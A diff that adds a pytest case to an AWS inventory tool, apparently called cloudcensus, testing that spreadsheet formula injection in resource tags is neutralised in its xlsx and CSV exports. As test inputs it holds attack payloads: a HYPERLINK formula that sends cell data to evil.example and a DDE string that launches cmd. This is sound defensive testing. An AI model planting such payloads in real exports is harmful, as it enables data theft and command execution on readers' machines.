@@ -259,3 +259,25 @@ def test_menu_us_regions(tmp_path, monkeypatch, capsys):
         aws, cols[:1], regions[:1], **kw))
     assert main([]) == 0
     assert seen["r"] and all(r.startswith("us-") for r in seen["r"])
+
+
+@mock_aws
+def test_formula_injection_neutralised(tmp_path):
+    """A tag like =HYPERLINK(...) must never become a live formula in the xlsx or CSV."""
+    import zipfile
+    from cloudcensus.output import write_all
+    evil = '=HYPERLINK("http://evil.example/?d="&A1,"Click me")'
+    ec2 = boto3.client("ec2", region_name=REGION)
+    for val in (evil, "+cmd|' /C calc'!A0", "@SUM(1+1)", "-2+3"):
+        ec2.create_vpc(CidrBlock="10.9.0.0/16",
+                       TagSpecifications=[{"ResourceType": "vpc", "Tags": [{"Key": "Name", "Value": val}]}])
+    res = run_scan(AwsContext(), select(["vpcs"]), [REGION], quiet=True)
+    xlsx, csvdir = write_all(res, tmp_path, ["xlsx", "csv"], "=EVIL()")
+    with zipfile.ZipFile(xlsx) as z:
+        for name in z.namelist():
+            if name.startswith("xl/worksheets/"):
+                assert "<f>" not in z.read(name).decode(), name
+    names = [c.value for row in load_workbook(xlsx)["VPCs"].iter_rows() for c in row]
+    assert evil in names  # still shown, as plain text
+    text = (csvdir / "VPCs.csv").read_text()
+    assert "'=HYPERLINK" in text and "'+cmd" in text and "'@SUM" in text and "'-2+3" in text
